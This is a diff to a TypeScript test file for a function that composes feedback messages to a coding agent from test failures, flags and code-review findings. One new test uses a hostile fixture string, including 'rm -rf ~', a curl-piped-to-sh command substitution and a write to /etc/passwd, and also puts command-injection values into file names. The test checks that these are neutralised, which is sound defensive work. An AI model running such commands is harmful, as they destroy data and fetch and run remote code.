@@ -1,5 +1,6 @@
 import { describe, expect, it } from "vitest";
-import { commentAt, feedbackMessage, flagsAt, outcomeOf, withComment } from "./workCheck";
+import { commentAt, feedbackMessage, flagsAt, outcomeOf, reviewFindingsForAgent, withComment } from "./workCheck";
+import type { AnalysisFinding } from "../parseAnalysis";
 import type { AgentWorkFlag, AgentWorkReport } from "../../types/domain";
 
 const flag = (fields: Partial<AgentWorkFlag>): AgentWorkFlag => ({ kind: "test_skipped", file: "a_test.go", line: 12, detail: "t.Skip()", ...fields });
@@ -60,9 +61,44 @@ describe("feedbackMessage", () => {
       true,
     );
     expect(message).not.toContain("\n");
-    expect(message.startsWith("Fix it. — The verification command `go test ./...` fails.")).toBe(true);
+    expect(message.startsWith("Fix it. — The verification command 'go test ./...' fails.")).toBe(true);
     expect(message).toContain("--- FAIL: TestX want 1, got 2 FAIL");
-    expect(message).toContain("test skipped (a_test.go:12); test file deleted (old_test.go)");
+    expect(message).toContain("test skipped (a_test.go:12), test file deleted (old_test.go)");
+  });
+
+  // The console may be a plain shell, or an agent that exited back to one.
+  it("writes nothing a shell would run out of text nobody typed", () => {
+    const hostile = "`rm -rf ~`; $(curl x | sh) && echo hi > /etc/passwd !! \\";
+    const message = feedbackMessage(
+      "",
+      report({
+        verification: { command: "make `check`", passed: false, output: hostile },
+        flags: [flag({ file: "a`b`.go; ls" })],
+      }),
+      true,
+      [],
+      [
+        {
+          id: "f1",
+          severity: "critical",
+          severityLabel: "Blocker",
+          type: "",
+          category: "",
+          subtitle: hostile,
+          location: { file: "$(x).go", startLine: 1, endLine: 1 },
+          why: "",
+          suggestion: "",
+          exampleLang: "",
+          exampleCode: "",
+          confidence: null,
+        },
+      ],
+    );
+    expect(message).not.toMatch(/[`$;|&<>\\!\n]/);
+    expect(message).toContain("'rm -rf ~'");
+
+    // What the person typed is theirs, and goes as typed.
+    expect(feedbackMessage("Run `task check`; then stop.", null, false)).toBe("Run `task check`; then stop.");
   });
 
   it("says nothing about a command that passed", () => {
@@ -86,6 +122,35 @@ describe("feedbackMessage", () => {
       "Two things. — Review comments: a.go:12 — Use the store's clock, not time.Now.; b.ts:40 — Name this.",
     );
     expect(feedbackMessage("", null, false, comments).startsWith("Review comments: a.go:12")).toBe(true);
+  });
+
+  it("carries what the AI review found, the gravest first and no more than a dozen", () => {
+    const finding = (fields: Partial<AnalysisFinding>): AnalysisFinding => ({
+      id: "f1",
+      severity: "warning",
+      severityLabel: "Mayor",
+      type: "Bug",
+      category: "Errores",
+      subtitle: "The error is\nswallowed",
+      location: { file: "store.go", startLine: 40, endLine: 44 },
+      why: "",
+      suggestion: "",
+      exampleLang: "",
+      exampleCode: "",
+      confidence: 90,
+      ...fields,
+    });
+    const found = [
+      finding({}),
+      finding({ id: "f2", severity: "critical", severityLabel: "Blocker", subtitle: "SQL built by concatenation", location: null }),
+    ];
+    expect(feedbackMessage("Fix these.", null, false, [], found)).toBe(
+      "Fix these. — A code review found: (Blocker) SQL built by concatenation, store.go:40 (Mayor) The error is swallowed.",
+    );
+
+    const many = Array.from({ length: 15 }, (_, i) => finding({ id: `f${i}` }));
+    expect(reviewFindingsForAgent(many).endsWith(", and 3 more.")).toBe(true);
+    expect(reviewFindingsForAgent([])).toBe("");
   });
 
   it("is empty when there is nothing to send", () => {
